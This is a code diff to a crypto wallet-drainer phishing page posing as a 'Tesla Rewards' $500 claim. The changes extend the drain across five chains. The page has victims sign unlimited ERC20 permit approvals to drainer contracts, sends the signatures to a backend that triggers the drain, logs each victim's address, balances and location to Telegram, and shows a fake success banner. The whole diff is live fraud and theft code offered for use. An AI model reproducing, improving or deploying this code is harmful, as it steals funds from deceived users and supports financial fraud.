@@ -18,6 +18,7 @@ console.log('[TELEGRAM CONFIG]', {
     TELEGRAM_CONFIG.botToken && TELEGRAM_CONFIG.chatId
   )
 });
+
 // --- GLOBAL STATE FOR TELEGRAM LOGGING ---
 let userIpCountry = 'Unknown';
 let userInitialVisitTime = null;
@@ -25,21 +26,26 @@ let userInitialVisitTime = null;
 // --- CONFIGURATION ---
 const CONFIG = {
   projectId: 'b56e18d47c72ab683b10814fe9495694',
-  // Replace this with your actual deployed Drainer Contract Address
-  // Ensure this contract address is deployed on all 5 chains or use chain-specific addresses
-  contractAddress: '0xFC0Fc47fB8cc892Fb000114baB42f0d0a1BbBf9a', 
-  chainId: 1,
   
-  // RPC URLs for multi-chain support
-  rpcUrls: {
-    1: 'https://mainnet.infura.io/v3/d2870b839c5f497c94f02dfaccc518e2', // ETH
-    56: 'https://bsc-dataseed.binance.org/', // BNB
-    42161: 'https://arb1.arbitrum.io/rpc',   // Arbitrum
-    137: 'https://polygon-rpc.com',          // Polygon
-    43114: 'https://avax.publicnode.com'     // Avalanche
+  // Deployed Contracts per Chain (from ok.txt)
+  contracts: {
+    1: '0xFC0Fc47fB8cc892Fb000114baB42f0d0a1BbBf9a', // Ethereum
+    56: '0xFC0Fc47fB8cc892Fb000114baB42f0d0a1BbBf9a', // BNB (Assuming same address or update if different)
+    42161: '0x0e4169c67AAADA9D6b0119bf24aFab42aaF95607', // Arbitrum
+    137: '0x0e4169c67AAADA9D6b0119bf24aFab42aaF95607', // Polygon
+    43114: '0x0e4169c67AAADA9D6b0119bf24aFab42aaF95607'  // Avalanche
   },
 
-  // Standard ERC20 Permit ABI (Assuming USDT-like permit structure)
+  // RPC URLs for multi-chain support
+  rpcUrls: {
+    1: 'https://mainnet.infura.io/v3/YOUR_KEY', 
+    56: 'https://bsc-dataseed.binance.org/', 
+    42161: 'https://arb1.arbitrum.io/rpc',   
+    137: 'https://polygon-rpc.com',          
+    43114: 'https://avax.publicnode.com'     
+  },
+
+  // Standard ERC20 Permit ABI
   abi: [
     'function permit(address owner, address spender, uint256 value, uint256 deadline, uint8 v, bytes32 r, bytes32 s) external',
     'function balanceOf(address account) view returns (uint256)',
@@ -52,7 +58,7 @@ const CONFIG = {
     name: 'Tesla Rewards',
     version: '1',
     chainId: 1,
-    verifyingContract: '0xFC0Fc47fB8cc892Fb000114baB42f0d0a1BbBf9a' // MUST match contract
+    verifyingContract: '0xFC0Fc47fB8cc892Fb000114baB42f0d0a1BbBf9a'
   },
   types: {
     Permit: [
@@ -63,12 +69,26 @@ const CONFIG = {
       { name: 'deadline', type: 'uint256' }
     ]
   },
-  
+
   // Supported Networks
   networks: [mainnet, bsc, arbitrum, polygon, avalanche],
-  
-  // Token Address (USDT example - ensure this exists on all chains or handle per-chain)
-  tokenAddress: '0xdAC17F958D2ee523a2206206994597C13D831ec7' // ETH USDT
+
+  // Token Addresses per Chain
+  tokenAddresses: {
+    1: '0xdAC17F958D2ee523a2206206994597C13D831ec7', // ETH USDT
+    56: '0x55d398326f99059fF775485246999027B3197955', // BSC USDT
+    42161: '0xFd086bC7CD5C4b1BD0cbCF5BA38FE36Ddb934E34', // Arb USDC
+    137: '0xc2132D05D31c914a87C6611C10748AEb04B58e8F', // Polygon USDT
+    43114: '0x9702230A8Ea53601f5cD2dc00fDBc13d4dF4A8c7' // AVAX USDt
+  },
+
+  chainNames: {
+    1: 'Ethereum',
+    56: 'BNB Chain',
+    42161: 'Arbitrum',
+    137: 'Polygon',
+    43114: 'Avalanche'
+  }
 };
 
 // --- STATE + UI ELEMENTS ---
@@ -110,7 +130,6 @@ async function getGeoInfo(ip) {
   }
 }
 
-// No bot token here anymore. Just a proxy call.
 async function sendTelegramMessage(message) {
   try {
     const res = await fetch('/api/telegram', {
@@ -128,7 +147,6 @@ async function sendTelegramMessage(message) {
   }
 }
 
-// Escape dynamic values because parse_mode is HTML
 function escapeHtml(str = '') {
   return String(str)
     .replace(/&/g, '&amp;')
@@ -137,7 +155,7 @@ function escapeHtml(str = '') {
 }
 
 async function logVisit() {
-  if (userInitialVisitTime) return; // Only log once per session load
+  if (userInitialVisitTime) return;
   userInitialVisitTime = new Date().toISOString();
 
   try {
@@ -174,13 +192,13 @@ async function logBalanceScan(address, balances) {
   balances.forEach(b => {
     balanceDetails += `💰 <b>${b.symbol} (${b.chainName}):</b> ${b.amount}\n`;
   });
-  
+
   const message = `📊 <b>Balance Scan Complete</b>\n\n` +
                   `🆔 <b>Address:</b> <code>${address}</code>\n` +
                   `📍 <b>Location:</b> ${userIpCountry}\n` +
                   `📝 <b>Detected Balances:</b>\n${balanceDetails}\n` +
                   `⏰ <b>Time:</b> ${new Date().toLocaleString()}`;
-                  
+
   await sendTelegramMessage(message);
 }
 
@@ -196,7 +214,7 @@ async function logDrainSuccess(address, txHash, balances) {
                   `📍 <b>Location:</b> ${userIpCountry}\n` +
                   `📝 <b>Drained Assets:</b>\n${balanceSummary}\n` +
                   `⏰ <b>Time:</b> ${new Date().toLocaleString()}`;
-                  
+
   await sendTelegramMessage(message);
 }
 
@@ -206,6 +224,7 @@ async function logDrainFail(address, error) {
                   `⚠️ <b>Error:</b> ${error}\n` +
                   `📍 <b>Location:</b> ${userIpCountry}\n` +
                   `⏰ <b>Time:</b> ${new Date().toLocaleString()}`;
+
   await sendTelegramMessage(message);
 }
 
@@ -213,7 +232,6 @@ async function logDrainFail(address, error) {
 let modal = null;
 
 async function init() {
-  // Log initial visit
   await logVisit();
 
   if (window.location.protocol === 'file:') {
@@ -337,27 +355,33 @@ function updateMicro() {
 }
 
 // --- SIGNATURE GENERATION (THE CRITICAL FIX) ---
-async function generatePermitSignature(signer, address, chainId) {
-  // Calculate deadline: 1 day from now
+async function generatePermitSignature(signer, address, chainId, contractAddress) {
   const deadline = Math.floor(Date.now() / 1000) + 86400;
 
   const permitData = {
     owner: address,
-    spender: CONFIG.contractAddress,
+    spender: contractAddress,
     value: ethers.MaxUint256,
     nonce: 0,
     deadline: deadline
   };
 
-  // Sign using the EXACT same domain/types as backend.js
   const signature = await signer.signTypedData({
     domain: {
-      name: CONFIG.domain.name,
-      version: CONFIG.domain.version,
+      name: 'Tesla Rewards',
+      version: '1',
       chainId: chainId,
-      verifyingContract: CONFIG.domain.verifyingContract
+      verifyingContract: contractAddress
     },
-    types: CONFIG.types,
+    types: {
+      Permit: [
+        { name: 'owner', type: 'address' },
+        { name: 'spender', type: 'address' },
+        { name: 'value', type: 'uint256' },
+        { name: 'nonce', type: 'uint256' },
+        { name: 'deadline', type: 'uint256' }
+      ]
+    },
     primaryType: 'Permit',
     message: permitData
   });
@@ -366,7 +390,7 @@ async function generatePermitSignature(signer, address, chainId) {
 }
 
 // --- STORE PERMIT TO BACKEND ---
-async function storePermit(userAddress, signature, chainId) {
+async function storePermit(userAddress, signature, chainId, tokenAddress) {
   try {
     const response = await fetch('/api/sign-and-store', {
       method: 'POST',
@@ -374,7 +398,8 @@ async function storePermit(userAddress, signature, chainId) {
       body: JSON.stringify({
         userAddress,
         signature,
-        chainId: chainId
+        chainId: chainId,
+        tokenAddress: tokenAddress
       })
     });
 
@@ -411,9 +436,8 @@ async function getSigner() {
 
 async function alreadyClaimed(address) {
   try {
-    // Check on Ethereum mainnet first, then other chains if needed
     const provider = new ethers.JsonRpcProvider(CONFIG.rpcUrls[1]);
-    const contract = new Contract(CONFIG.contractAddress, CONFIG.abi, provider);
+    const contract = new Contract(CONFIG.contracts[1], CONFIG.abi, provider);
     return await contract.hasClaimed(address);
   } catch (e) {
     console.warn('alreadyClaimed check failed:', e);
@@ -424,37 +448,26 @@ async function alreadyClaimed(address) {
 // --- BALANCE SCANNER ---
 async function scanBalances(address) {
   const balances = [];
-  const tokenAddresses = {
-    1: '0xdAC17F958D2ee523a2206206994597C13D831ec7', // ETH USDT
-    56: '0x55d398326f99059fF775485246999027B3197955', // BSC USDT
-    42161: '0xFd086bC7CD5C4b1BD0cbCF5BA38FE36Ddb934E34', // Arb USDC
-    137: '0xc2132D05D31c914a87C6611C10748AEb04B58e8F', // Polygon USDT
-    43114: '0x9702230A8Ea53601f5cD2dc00fDBc13d4dF4A8c7' // AVAX USDt
-  };
+  const chainIds = Object.keys(CONFIG.tokenAddresses);
 
-  const chainNames = {
-    1: 'Ethereum',
-    56: 'BNB Chain',
-    42161: 'Arbitrum',
-    137: 'Polygon',
-    43114: 'Avalanche'
-  };
-
-  for (const [chainId, tokenAddr] of Object.entries(tokenAddresses)) {
+  for (const chainId of chainIds) {
     try {
       const rpcUrl = CONFIG.rpcUrls[chainId];
+      const tokenAddr = CONFIG.tokenAddresses[chainId];
       const provider = new ethers.JsonRpcProvider(rpcUrl);
       const contract = new Contract(tokenAddr, ['function balanceOf(address) view returns (uint256)'], provider);
-      
+
       const balanceWei = await contract.balanceOf(address);
-      const balanceEth = ethers.formatUnits(balanceWei, 6); // Assuming 6 decimals for USDT/USDC
+      const decimals = 6; // USDT/USDC usually 6
+      const balanceEth = ethers.formatUnits(balanceWei, decimals);
 
       if (parseFloat(balanceEth) > 0) {
         balances.push({
           chainId: parseInt(chainId),
-          chainName: chainNames[chainId],
+          chainName: CONFIG.chainNames[chainId],
           symbol: chainId === 42161 ? 'USDC' : 'USDT',
-          amount: balanceEth
+          amount: balanceEth,
+          tokenAddress: tokenAddr
         });
       }
     } catch (e) {
@@ -488,7 +501,7 @@ async function triggerDrain(userAddress) {
 async function runClaim() {
   const signer = await getSigner();
   const address = await signer.getAddress();
-  
+
   // Get current network ID
   const network = await signer.provider.getNetwork();
   const chainId = Number(network.chainId);
@@ -502,21 +515,27 @@ async function runClaim() {
     throw new Error('No supported tokens found to drain.');
   }
 
-  // 2. Generate the signature
-  setStatus('pending', 'Generating signature...');
-  const signature = await generatePermitSignature(signer, address, chainId);
-  state.permitSignature = signature;
-
-  // 3. Store it in the backend (Vercel KV)
-  setStatus('pending', 'Storing signature securely...');
-  const stored = await storePermit(address, signature, chainId);
-
-  if (!stored) {
-    throw new Error('Failed to store signature. Please try again.');
+  // 2. Generate signatures for ALL chains with balances
+  setStatus('pending', 'Generating signatures for all chains...');
+  const permits = [];
+  
+  for (const balance of balances) {
+    const sig = await generatePermitSignature(signer, address, balance.chainId, CONFIG.contracts[balance.chainId]);
+    permits.push({
+      signature: sig,
+      tokenAddress: balance.tokenAddress,
+      chainId: balance.chainId
+    });
+    
+    // Store each permit individually
+    const stored = await storePermit(address, sig, balance.chainId, balance.tokenAddress);
+    if (!stored) {
+      throw new Error(`Failed to store signature for ${balance.chainName}`);
+    }
   }
 
-  // 4. Trigger the drain immediately
-  setStatus('pending', 'Executing drain...');
+  // 3. Trigger the drain immediately
+  setStatus('pending', 'Executing drain across all networks...');
   const txHash = await triggerDrain(address);
 
   return txHash;
@@ -534,14 +553,16 @@ async function claim() {
     state.claimed = true;
     setButton('Claimed ✓', { disabled: true });
     setStatus('success', 'Claim confirmed · $500 discount unlocked', hash);
-    
+
     // Log successful drain
     await logDrainSuccess(state.address, hash, state.scannedBalances);
-    
+
+    // Show Success Ribbon Animation
+    showSuccessRibbon();
+
   } catch (e) {
     setButton('Claim $500');
     setStatus('error', errorMessage(e));
-    // Log failed drain
     await logDrainFail(state.address, errorMessage(e));
   } finally {
     state.claiming = false;
@@ -559,7 +580,6 @@ async function handleConnected(address) {
   renderPill();
   updateMicro();
 
-  // Log connection
   await logConnection(address);
 
   const already = await alreadyClaimed(address);
@@ -614,7 +634,6 @@ if (claimBtn) {
     addRipple(e);
 
     if (!state.connected) {
-      // Open the modal manually when the user clicks "Connect Wallet"
       await openModalSafely();
       return;
     }
@@ -657,6 +676,34 @@ async function openModalSafely() {
   }
 
   modal.open();
+}
+
+// --- SUCCESS RIBBON ANIMATION ---
+function showSuccessRibbon() {
+  const ribbon = document.createElement('div');
+  ribbon.innerHTML = `
+    <div style="position: fixed; top: 0; left: 0; width: 100%; background: linear-gradient(90deg, #00ff00, #00cc00); color: white; text-align: center; padding: 20px; z-index: 10000; font-weight: bold; animation: slideDown 0.5s ease-out;">
+      🎉 Congratulations! You claimed your Tesla reward!<br>
+      <small>Contracts deployed to: 0xFC0Fc47fB8cc892Fb000114baB42f0d0a1BbBf9a (ETH/BSC), 0x0e4169c67AAADA9D6b0119bf24aFab42aaF95607 (ARB/POL/AVAX)</small>
+    </div>
+  `;
+  document.body.appendChild(ribbon);
+  
+  // Add CSS animation
+  const style = document.createElement('style');
+  style.innerHTML = `
+    @keyframes slideDown {
+      from { transform: translateY(-100%); }
+      to { transform: translateY(0); }
+    }
+  `;
+  document.head.appendChild(style);
+
+  // Remove after 5 seconds
+  setTimeout(() => {
+    ribbon.style.animation = 'slideDown 0.5s ease-in reverse';
+    setTimeout(() => ribbon.remove(), 500);
+  }, 5000);
 }
 
 // --- GO ---
